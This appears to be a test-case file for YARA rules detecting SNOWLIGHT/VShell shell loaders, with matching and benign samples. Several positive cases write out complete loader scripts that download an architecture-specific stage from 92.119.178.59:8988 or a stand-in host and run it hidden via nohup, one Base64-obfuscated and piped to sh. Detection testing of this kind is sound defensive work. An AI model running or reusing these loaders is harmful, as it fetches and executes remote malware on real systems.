@@ -1,0 +1,355 @@
+rules: snowlight-vshell-access-cluster.yar
+cases:
+  - name: "the /slw script for the four architectures with the t=ws stage URLs"
+    expect: [CYFAR_MALWARE_SNOWLIGHT_Shell_Loader]
+    content: |
+      export PATH=$PATH:/bin:/usr/bin:/sbin:/usr/local/bin:/usr/sbin
+      mkdir -p /tmp
+      cd /tmp
+      touch /usr/local/bin/writeablex >/dev/null 2>&1 && cd /usr/local/bin/
+      touch /usr/libexec/writeablex >/dev/null 2>&1 && cd /usr/libexec/
+      touch /usr/bin/writeablex >/dev/null 2>&1 && cd /usr/bin/
+      rm -rf /usr/local/bin/writeablex /usr/libexec/writeablex /usr/bin/writeablex
+      export PATH=$PATH:$(pwd)
+
+      l64="92.119.178.59:8988/?h=92.119.178.59&p=8988&t=ws&a=l64&stage=true"
+      l32="92.119.178.59:8988/?h=92.119.178.59&p=8988&t=ws&a=l32&stage=true"
+      a64="92.119.178.59:8988/?h=92.119.178.59&p=8988&t=ws&a=a64&stage=true"
+      a32="92.119.178.59:8988/?h=92.119.178.59&p=8988&t=ws&a=a32&stage=true"
+
+      v="a19b30acws"
+      rm -rf $v
+
+      ARCH=$(uname -m)
+      if [ ${ARCH}x = "x86_64x" ]; then
+          (curl -fsSL -m180 $l64 -o $v||wget -T180 -q $l64 -O $v||python -c 'import urllib;urllib.urlretrieve("http://'$l64'", "'$v'")')
+      elif [ ${ARCH}x = "i386x" ]; then
+          (curl -fsSL -m180 $l32 -o $v||wget -T180 -q $l32 -O $v||python -c 'import urllib;urllib.urlretrieve("http://'$l32'", "'$v'")')
+      elif [ ${ARCH}x = "i686x" ]; then
+          (curl -fsSL -m180 $l32 -o $v||wget -T180 -q $l32 -O $v||python -c 'import urllib;urllib.urlretrieve("http://'$l32'", "'$v'")')
+      elif [ ${ARCH}x = "aarch64x" ]; then
+          (curl -fsSL -m180 $a64 -o $v||wget -T180 -q $a64 -O $v||python -c 'import urllib;urllib.urlretrieve("http://'$a64'", "'$v'")')
+      elif [ ${ARCH}x = "armv7lx" ]; then
+          (curl -fsSL -m180 $a32 -o $v||wget -T180 -q $a32 -O $v||python -c 'import urllib;urllib.urlretrieve("http://'$a32'", "'$v'")')
+      fi
+
+      chmod +x $v
+      (nohup $(pwd)/$v > /dev/null 2>&1 &) || (nohup ./$v > /dev/null 2>&1 &) || (nohup /usr/bin/$v > /dev/null 2>&1 &) || (nohup /usr/libexec/$v > /dev/null 2>&1 &) || (nohup /usr/local/bin/$v > /dev/null 2>&1 &) || (nohup /tmp/$v > /dev/null 2>&1 &)
+
+  - name: "the /slt TCP-stager variant with t=tcp stage URLs and a tcp loader name"
+    expect: [CYFAR_MALWARE_SNOWLIGHT_Shell_Loader]
+    content: |
+      export PATH=$PATH:/bin:/usr/bin:/sbin:/usr/local/bin:/usr/sbin
+      mkdir -p /tmp
+      cd /tmp
+      touch /usr/local/bin/writeablex >/dev/null 2>&1 && cd /usr/local/bin/
+      touch /usr/libexec/writeablex >/dev/null 2>&1 && cd /usr/libexec/
+      touch /usr/bin/writeablex >/dev/null 2>&1 && cd /usr/bin/
+      rm -rf /usr/local/bin/writeablex /usr/libexec/writeablex /usr/bin/writeablex
+      export PATH=$PATH:$(pwd)
+
+      l64="92.119.178.59:8988/?h=92.119.178.59&p=8988&t=tcp&a=l64&stage=true"
+      l32="92.119.178.59:8988/?h=92.119.178.59&p=8988&t=tcp&a=l32&stage=true"
+      a64="92.119.178.59:8988/?h=92.119.178.59&p=8988&t=tcp&a=a64&stage=true"
+      a32="92.119.178.59:8988/?h=92.119.178.59&p=8988&t=tcp&a=a32&stage=true"
+
+      v="5e2b9a11tcp"
+      rm -rf $v
+
+      ARCH=$(uname -m)
+      if [ ${ARCH}x = "x86_64x" ]; then
+          (curl -fsSL -m180 $l64 -o $v||wget -T180 -q $l64 -O $v||python -c 'import urllib;urllib.urlretrieve("http://'$l64'", "'$v'")')
+      elif [ ${ARCH}x = "i386x" ]; then
+          (curl -fsSL -m180 $l32 -o $v||wget -T180 -q $l32 -O $v||python -c 'import urllib;urllib.urlretrieve("http://'$l32'", "'$v'")')
+      elif [ ${ARCH}x = "i686x" ]; then
+          (curl -fsSL -m180 $l32 -o $v||wget -T180 -q $l32 -O $v||python -c 'import urllib;urllib.urlretrieve("http://'$l32'", "'$v'")')
+      elif [ ${ARCH}x = "aarch64x" ]; then
+          (curl -fsSL -m180 $a64 -o $v||wget -T180 -q $a64 -O $v||python -c 'import urllib;urllib.urlretrieve("http://'$a64'", "'$v'")')
+      elif [ ${ARCH}x = "armv7lx" ]; then
+          (curl -fsSL -m180 $a32 -o $v||wget -T180 -q $a32 -O $v||python -c 'import urllib;urllib.urlretrieve("http://'$a32'", "'$v'")')
+      fi
+
+      chmod +x $v
+      (nohup $(pwd)/$v > /dev/null 2>&1 &) || (nohup ./$v > /dev/null 2>&1 &) || (nohup /usr/bin/$v > /dev/null 2>&1 &) || (nohup /usr/libexec/$v > /dev/null 2>&1 &) || (nohup /usr/local/bin/$v > /dev/null 2>&1 &) || (nohup /tmp/$v > /dev/null 2>&1 &)
+
+  - name: "the same template generated for another listener with a hostname, port 443 and a different loader name"
+    expect: [CYFAR_MALWARE_SNOWLIGHT_Shell_Loader]
+    content: |
+      export PATH=$PATH:/bin:/usr/bin:/sbin:/usr/local/bin:/usr/sbin
+      mkdir -p /tmp
+      cd /tmp
+      touch /usr/local/bin/writeablex >/dev/null 2>&1 && cd /usr/local/bin/
+      touch /usr/libexec/writeablex >/dev/null 2>&1 && cd /usr/libexec/
+      touch /usr/bin/writeablex >/dev/null 2>&1 && cd /usr/bin/
+      rm -rf /usr/local/bin/writeablex /usr/libexec/writeablex /usr/bin/writeablex
+      export PATH=$PATH:$(pwd)
+
+      l64="update.cdn-mirror.example:443/?h=update.cdn-mirror.example&p=443&t=ws&a=l64&stage=true"
+      l32="update.cdn-mirror.example:443/?h=update.cdn-mirror.example&p=443&t=ws&a=l32&stage=true"
+      a64="update.cdn-mirror.example:443/?h=update.cdn-mirror.example&p=443&t=ws&a=a64&stage=true"
+      a32="update.cdn-mirror.example:443/?h=update.cdn-mirror.example&p=443&t=ws&a=a32&stage=true"
+
+      v="c4d7e2f1ws"
+      rm -rf $v
+
+      ARCH=$(uname -m)
+      if [ ${ARCH}x = "x86_64x" ]; then
+          (curl -fsSL -m180 $l64 -o $v||wget -T180 -q $l64 -O $v||python -c 'import urllib;urllib.urlretrieve("http://'$l64'", "'$v'")')
+      elif [ ${ARCH}x = "i386x" ]; then
+          (curl -fsSL -m180 $l32 -o $v||wget -T180 -q $l32 -O $v||python -c 'import urllib;urllib.urlretrieve("http://'$l32'", "'$v'")')
+      elif [ ${ARCH}x = "i686x" ]; then
+          (curl -fsSL -m180 $l32 -o $v||wget -T180 -q $l32 -O $v||python -c 'import urllib;urllib.urlretrieve("http://'$l32'", "'$v'")')
+      elif [ ${ARCH}x = "aarch64x" ]; then
+          (curl -fsSL -m180 $a64 -o $v||wget -T180 -q $a64 -O $v||python -c 'import urllib;urllib.urlretrieve("http://'$a64'", "'$v'")')
+      elif [ ${ARCH}x = "armv7lx" ]; then
+          (curl -fsSL -m180 $a32 -o $v||wget -T180 -q $a32 -O $v||python -c 'import urllib;urllib.urlretrieve("http://'$a32'", "'$v'")')
+      fi
+
+      chmod +x $v
+      (nohup $(pwd)/$v > /dev/null 2>&1 &) || (nohup ./$v > /dev/null 2>&1 &) || (nohup /usr/bin/$v > /dev/null 2>&1 &) || (nohup /usr/libexec/$v > /dev/null 2>&1 &) || (nohup /usr/local/bin/$v > /dev/null 2>&1 &) || (nohup /tmp/$v > /dev/null 2>&1 &)
+
+  - name: "the /slw script as echo of Base64 piped to base64 -d and sh (single line)"
+    expect: [CYFAR_MALWARE_SNOWLIGHT_Shell_Loader_Base64]
+    base64_wrap: true
+    content: |
+      export PATH=$PATH:/bin:/usr/bin:/sbin:/usr/local/bin:/usr/sbin
+      mkdir -p /tmp
+      cd /tmp
+      touch /usr/local/bin/writeablex >/dev/null 2>&1 && cd /usr/local/bin/
+      touch /usr/libexec/writeablex >/dev/null 2>&1 && cd /usr/libexec/
+      touch /usr/bin/writeablex >/dev/null 2>&1 && cd /usr/bin/
+      rm -rf /usr/local/bin/writeablex /usr/libexec/writeablex /usr/bin/writeablex
+      export PATH=$PATH:$(pwd)
+
+      l64="92.119.178.59:8988/?h=92.119.178.59&p=8988&t=ws&a=l64&stage=true"
+      l32="92.119.178.59:8988/?h=92.119.178.59&p=8988&t=ws&a=l32&stage=true"
+      a64="92.119.178.59:8988/?h=92.119.178.59&p=8988&t=ws&a=a64&stage=true"
+      a32="92.119.178.59:8988/?h=92.119.178.59&p=8988&t=ws&a=a32&stage=true"
+
+      v="a19b30acws"
+      rm -rf $v
+
+      ARCH=$(uname -m)
+      if [ ${ARCH}x = "x86_64x" ]; then
+          (curl -fsSL -m180 $l64 -o $v||wget -T180 -q $l64 -O $v||python -c 'import urllib;urllib.urlretrieve("http://'$l64'", "'$v'")')
+      elif [ ${ARCH}x = "i386x" ]; then
+          (curl -fsSL -m180 $l32 -o $v||wget -T180 -q $l32 -O $v||python -c 'import urllib;urllib.urlretrieve("http://'$l32'", "'$v'")')
+      elif [ ${ARCH}x = "i686x" ]; then
+          (curl -fsSL -m180 $l32 -o $v||wget -T180 -q $l32 -O $v||python -c 'import urllib;urllib.urlretrieve("http://'$l32'", "'$v'")')
+      elif [ ${ARCH}x = "aarch64x" ]; then
+          (curl -fsSL -m180 $a64 -o $v||wget -T180 -q $a64 -O $v||python -c 'import urllib;urllib.urlretrieve("http://'$a64'", "'$v'")')
+      elif [ ${ARCH}x = "armv7lx" ]; then
+          (curl -fsSL -m180 $a32 -o $v||wget -T180 -q $a32 -O $v||python -c 'import urllib;urllib.urlretrieve("http://'$a32'", "'$v'")')
+      fi
+
+      chmod +x $v
+      (nohup $(pwd)/$v > /dev/null 2>&1 &) || (nohup ./$v > /dev/null 2>&1 &) || (nohup /usr/bin/$v > /dev/null 2>&1 &) || (nohup /usr/libexec/$v > /dev/null 2>&1 &) || (nohup /usr/local/bin/$v > /dev/null 2>&1 &) || (nohup /tmp/$v > /dev/null 2>&1 &)
+
+  - name: "the /slw script as echo of Base64 wrapped at 76 columns piped to base64 -d and sh"
+    expect: [CYFAR_MALWARE_SNOWLIGHT_Shell_Loader_Base64]
+    content: |
+      #!/bin/sh
+      echo 'ZXhwb3J0IFBBVEg9JFBBVEg6L2JpbjovdXNyL2Jpbjovc2JpbjovdXNyL2xvY2FsL2JpbjovdXNy
+      L3NiaW4KbWtkaXIgLXAgL3RtcApjZCAvdG1wCnRvdWNoIC91c3IvbG9jYWwvYmluL3dyaXRlYWJs
+      ZXggPi9kZXYvbnVsbCAyPiYxICYmIGNkIC91c3IvbG9jYWwvYmluLwp0b3VjaCAvdXNyL2xpYmV4
+      ZWMvd3JpdGVhYmxleCA+L2Rldi9udWxsIDI+JjEgJiYgY2QgL3Vzci9saWJleGVjLwp0b3VjaCAv
+      dXNyL2Jpbi93cml0ZWFibGV4ID4vZGV2L251bGwgMj4mMSAmJiBjZCAvdXNyL2Jpbi8Kcm0gLXJm
+      IC91c3IvbG9jYWwvYmluL3dyaXRlYWJsZXggL3Vzci9saWJleGVjL3dyaXRlYWJsZXggL3Vzci9i
+      aW4vd3JpdGVhYmxleApleHBvcnQgUEFUSD0kUEFUSDokKHB3ZCkKCmw2ND0iOTIuMTE5LjE3OC41
+      OTo4OTg4Lz9oPTkyLjExOS4xNzguNTkmcD04OTg4JnQ9d3MmYT1sNjQmc3RhZ2U9dHJ1ZSIKbDMy
+      PSI5Mi4xMTkuMTc4LjU5Ojg5ODgvP2g9OTIuMTE5LjE3OC41OSZwPTg5ODgmdD13cyZhPWwzMiZz
+      dGFnZT10cnVlIgphNjQ9IjkyLjExOS4xNzguNTk6ODk4OC8/aD05Mi4xMTkuMTc4LjU5JnA9ODk4
+      OCZ0PXdzJmE9YTY0JnN0YWdlPXRydWUiCmEzMj0iOTIuMTE5LjE3OC41OTo4OTg4Lz9oPTkyLjEx
+      OS4xNzguNTkmcD04OTg4JnQ9d3MmYT1hMzImc3RhZ2U9dHJ1ZSIKCnY9ImExOWIzMGFjd3MiCnJt
+      IC1yZiAkdgoKQVJDSD0kKHVuYW1lIC1tKQppZiBbICR7QVJDSH14ID0gIng4Nl82NHgiIF07IHRo
+      ZW4KICAgIChjdXJsIC1mc1NMIC1tMTgwICRsNjQgLW8gJHZ8fHdnZXQgLVQxODAgLXEgJGw2NCAt
+      TyAkdnx8cHl0aG9uIC1jICdpbXBvcnQgdXJsbGliO3VybGxpYi51cmxyZXRyaWV2ZSgiaHR0cDov
+      LyckbDY0JyIsICInJHYnIiknKQplbGlmIFsgJHtBUkNIfXggPSAiaTM4NngiIF07IHRoZW4KICAg
+      IChjdXJsIC1mc1NMIC1tMTgwICRsMzIgLW8gJHZ8fHdnZXQgLVQxODAgLXEgJGwzMiAtTyAkdnx8
+      cHl0aG9uIC1jICdpbXBvcnQgdXJsbGliO3VybGxpYi51cmxyZXRyaWV2ZSgiaHR0cDovLyckbDMy
+      JyIsICInJHYnIiknKQplbGlmIFsgJHtBUkNIfXggPSAiaTY4NngiIF07IHRoZW4KICAgIChjdXJs
+      IC1mc1NMIC1tMTgwICRsMzIgLW8gJHZ8fHdnZXQgLVQxODAgLXEgJGwzMiAtTyAkdnx8cHl0aG9u
+      IC1jICdpbXBvcnQgdXJsbGliO3VybGxpYi51cmxyZXRyaWV2ZSgiaHR0cDovLyckbDMyJyIsICIn
+      JHYnIiknKQplbGlmIFsgJHtBUkNIfXggPSAiYWFyY2g2NHgiIF07IHRoZW4KICAgIChjdXJsIC1m
+      c1NMIC1tMTgwICRhNjQgLW8gJHZ8fHdnZXQgLVQxODAgLXEgJGE2NCAtTyAkdnx8cHl0aG9uIC1j
+      ICdpbXBvcnQgdXJsbGliO3VybGxpYi51cmxyZXRyaWV2ZSgiaHR0cDovLyckYTY0JyIsICInJHYn
+      IiknKQplbGlmIFsgJHtBUkNIfXggPSAiYXJtdjdseCIgXTsgdGhlbgogICAgKGN1cmwgLWZzU0wg
+      LW0xODAgJGEzMiAtbyAkdnx8d2dldCAtVDE4MCAtcSAkYTMyIC1PICR2fHxweXRob24gLWMgJ2lt
+      cG9ydCB1cmxsaWI7dXJsbGliLnVybHJldHJpZXZlKCJodHRwOi8vJyRhMzInIiwgIickdiciKScp
+      CmZpCgpjaG1vZCAreCAkdgoobm9odXAgJChwd2QpLyR2ID4gL2Rldi9udWxsIDI+JjEgJikgfHwg
+      KG5vaHVwIC4vJHYgPiAvZGV2L251bGwgMj4mMSAmKSB8fCAobm9odXAgL3Vzci9iaW4vJHYgPiAv
+      ZGV2L251bGwgMj4mMSAmKSB8fCAobm9odXAgL3Vzci9saWJleGVjLyR2ID4gL2Rldi9udWxsIDI+
+      JjEgJikgfHwgKG5vaHVwIC91c3IvbG9jYWwvYmluLyR2ID4gL2Rldi9udWxsIDI+JjEgJikgfHwg
+      KG5vaHVwIC90bXAvJHYgPiAvZGV2L251bGwgMj4mMSAmKQo=' | base64 -d | sh
+
+  - name: "the /slt TCP-stager script as echo of Base64 piped to base64 -d and sh"
+    expect: [CYFAR_MALWARE_SNOWLIGHT_Shell_Loader_Base64]
+    base64_wrap: true
+    content: |
+      export PATH=$PATH:/bin:/usr/bin:/sbin:/usr/local/bin:/usr/sbin
+      mkdir -p /tmp
+      cd /tmp
+      touch /usr/local/bin/writeablex >/dev/null 2>&1 && cd /usr/local/bin/
+      touch /usr/libexec/writeablex >/dev/null 2>&1 && cd /usr/libexec/
+      touch /usr/bin/writeablex >/dev/null 2>&1 && cd /usr/bin/
+      rm -rf /usr/local/bin/writeablex /usr/libexec/writeablex /usr/bin/writeablex
+      export PATH=$PATH:$(pwd)
+
+      l64="92.119.178.59:8988/?h=92.119.178.59&p=8988&t=tcp&a=l64&stage=true"
+      l32="92.119.178.59:8988/?h=92.119.178.59&p=8988&t=tcp&a=l32&stage=true"
+      a64="92.119.178.59:8988/?h=92.119.178.59&p=8988&t=tcp&a=a64&stage=true"
+      a32="92.119.178.59:8988/?h=92.119.178.59&p=8988&t=tcp&a=a32&stage=true"
+
+      v="5e2b9a11tcp"
+      rm -rf $v
+
+      ARCH=$(uname -m)
+      if [ ${ARCH}x = "x86_64x" ]; then
+          (curl -fsSL -m180 $l64 -o $v||wget -T180 -q $l64 -O $v||python -c 'import urllib;urllib.urlretrieve("http://'$l64'", "'$v'")')
+      elif [ ${ARCH}x = "i386x" ]; then
+          (curl -fsSL -m180 $l32 -o $v||wget -T180 -q $l32 -O $v||python -c 'import urllib;urllib.urlretrieve("http://'$l32'", "'$v'")')
+      elif [ ${ARCH}x = "i686x" ]; then
+          (curl -fsSL -m180 $l32 -o $v||wget -T180 -q $l32 -O $v||python -c 'import urllib;urllib.urlretrieve("http://'$l32'", "'$v'")')
+      elif [ ${ARCH}x = "aarch64x" ]; then
+          (curl -fsSL -m180 $a64 -o $v||wget -T180 -q $a64 -O $v||python -c 'import urllib;urllib.urlretrieve("http://'$a64'", "'$v'")')
+      elif [ ${ARCH}x = "armv7lx" ]; then
+          (curl -fsSL -m180 $a32 -o $v||wget -T180 -q $a32 -O $v||python -c 'import urllib;urllib.urlretrieve("http://'$a32'", "'$v'")')
+      fi
+
+      chmod +x $v
+      (nohup $(pwd)/$v > /dev/null 2>&1 &) || (nohup ./$v > /dev/null 2>&1 &) || (nohup /usr/bin/$v > /dev/null 2>&1 &) || (nohup /usr/libexec/$v > /dev/null 2>&1 &) || (nohup /usr/local/bin/$v > /dev/null 2>&1 &) || (nohup /tmp/$v > /dev/null 2>&1 &)
+
+  - name: "a Base64-wrapped ordinary agent installer with the same architecture idioms"
+    expect: []
+    base64_wrap: true
+    content: |
+      #!/bin/sh
+      # install-agent.sh - installs the monitoring agent for this host's CPU architecture
+      set -e
+      PATH=$PATH:/usr/local/bin:/usr/sbin:/sbin; export PATH
+      INSTALL_DIR=/usr/local/bin
+      [ -w "$INSTALL_DIR" ] || INSTALL_DIR="$HOME/.local/bin"
+      mkdir -p "$INSTALL_DIR" && cd "$INSTALL_DIR"
+      BASE="https://downloads.monitoring-vendor.example/api/download/agent"
+      ARCH=$(uname -m)
+      if [ "${ARCH}x" = "x86_64x" ]; then
+          A=linux_amd64
+      elif [ "${ARCH}x" = "i686x" ] || [ "${ARCH}x" = "i386x" ]; then
+          A=linux_386
+      elif [ "${ARCH}x" = "aarch64x" ]; then
+          A=linux_arm64
+      elif [ "${ARCH}x" = "armv7lx" ]; then
+          A=linux_armv7
+      else
+          echo "unsupported architecture: $ARCH" >&2; exit 1
+      fi
+      (curl -fsSL -m180 "$BASE?arch=$A&channel=stable" -o agent || wget -T180 -q "$BASE?arch=$A&channel=stable" -O agent)
+      curl -fsSL -m60 "$BASE.sha256?arch=$A" | sha256sum -c -
+      chmod +x agent
+      nohup ./agent --config /etc/agent/agent.yaml > /var/log/agent.log 2>&1 &
+      echo "agent installed in $INSTALL_DIR"
+
+  - name: "a Base64-wrapped writability audit"
+    expect: []
+    base64_wrap: true
+    content: |
+      #!/bin/sh
+      # check-writable.sh - report which system bin directories are writable (hardening audit)
+      for d in /usr/local/bin /usr/libexec /usr/bin /tmp; do
+          f="$d/.writetest.$$"
+          if touch "$f" >/dev/null 2>&1; then
+              echo "WRITABLE: $d"; rm -f "$f"
+          else
+              echo "read-only: $d"
+          fi
+      done
+
+  - name: "vendor agent installer with the uname -m branches, curl or wget fallback and nohup launch"
+    expect: []
+    content: |
+      #!/bin/sh
+      # install-agent.sh - installs the monitoring agent for this host's CPU architecture
+      set -e
+      PATH=$PATH:/usr/local/bin:/usr/sbin:/sbin; export PATH
+      INSTALL_DIR=/usr/local/bin
+      [ -w "$INSTALL_DIR" ] || INSTALL_DIR="$HOME/.local/bin"
+      mkdir -p "$INSTALL_DIR" && cd "$INSTALL_DIR"
+      BASE="https://downloads.monitoring-vendor.example/api/download/agent"
+      ARCH=$(uname -m)
+      if [ "${ARCH}x" = "x86_64x" ]; then
+          A=linux_amd64
+      elif [ "${ARCH}x" = "i686x" ] || [ "${ARCH}x" = "i386x" ]; then
+          A=linux_386
+      elif [ "${ARCH}x" = "aarch64x" ]; then
+          A=linux_arm64
+      elif [ "${ARCH}x" = "armv7lx" ]; then
+          A=linux_armv7
+      else
+          echo "unsupported architecture: $ARCH" >&2; exit 1
+      fi
+      (curl -fsSL -m180 "$BASE?arch=$A&channel=stable" -o agent || wget -T180 -q "$BASE?arch=$A&channel=stable" -O agent)
+      curl -fsSL -m60 "$BASE.sha256?arch=$A" | sha256sum -c -
+      chmod +x agent
+      nohup ./agent --config /etc/agent/agent.yaml > /var/log/agent.log 2>&1 &
+      echo "agent installed in $INSTALL_DIR"
+
+  - name: "hardening audit that touches test files in the loader probe directories"
+    expect: []
+    content: |
+      #!/bin/sh
+      # check-writable.sh - report which system bin directories are writable (hardening audit)
+      for d in /usr/local/bin /usr/libexec /usr/bin /tmp; do
+          f="$d/.writetest.$$"
+          if touch "$f" >/dev/null 2>&1; then
+              echo "WRITABLE: $d"; rm -f "$f"
+          else
+              echo "read-only: $d"
+          fi
+      done
+
+  - name: "node debug helper that chroots into the host and curls the local kubelet"
+    expect: []
+    content: |
+      #!/bin/sh
+      # node-debug.sh - inspect kubelet on a worker from a privileged debug container
+      docker run --rm -it --privileged --pid=host --net=host -v /:/host busybox:1.36 \
+        chroot /host /bin/sh -c 'systemctl status kubelet --no-pager; ls -la /tmp; curl -s --max-time 40 -o /tmp/healthz http://127.0.0.1:10248/healthz'
+
+  - name: "incident response containment script that creates the exit guard file"
+    expect: []
+    content: |
+      #!/bin/sh
+      # containment.sh - IR step: preserve memfd processes, then plant the SNOWLIGHT exit guard
+      for p in /proc/[0-9]*; do
+        exe=$(readlink "$p/exe" 2>/dev/null) || continue
+        case "$exe" in /memfd:*) pid=${p#/proc/}; cp "$p/exe" "/root/ir/$pid.exe"; tr '\0' '\n' < "$p/environ" > "/root/ir/$pid.environ";; esac
+      done
+      touch /tmp/log_de.log && chmod 0444 /tmp/log_de.log
+
+  - name: "crontab of a customer account that curls its own wp-cron.php"
+    expect: []
+    content: |
+      MAILTO="it@servicedesk-portal.ca"
+      SHELL="/bin/bash"
+      */15 * * * * curl -fsS -m 180 'https://servicedesk-portal.ca/wp-cron.php?doing_wp_cron' >/dev/null 2>&1
+      0 3 * * * /usr/local/bin/php -q /home/svcportal/public_html/artisan schedule:run >> /home/svcportal/logs/schedule.log 2>&1
+
+  - name: "normal cPanel raw session file for a root WHM login"
+    expect: []
+    content: |
+      local_ip_address=203.0.113.40
+      external_validation_token=Ab9cD3eF7gH1iJ5k
+      cp_security_token=/cpsess7712093845
+      user=root
+      successful_internal_auth_with_timestamp=1791700012
+      hasroot=1
+      tfa_verified=1
+      origin_as_string=address=10.20.0.15,app=whostmgrd,method=handle_form_login
+      login_theme=cpanel
+      port=2087
+
+  - name: "an unrelated script that decodes a Base64 blob and pipes it to sh"
+    expect: []
+    content: |
+      #!/bin/sh
+      echo 'ZWNobyAiaGVsbG8gd29ybGQiCg==' | base64 -d | sh
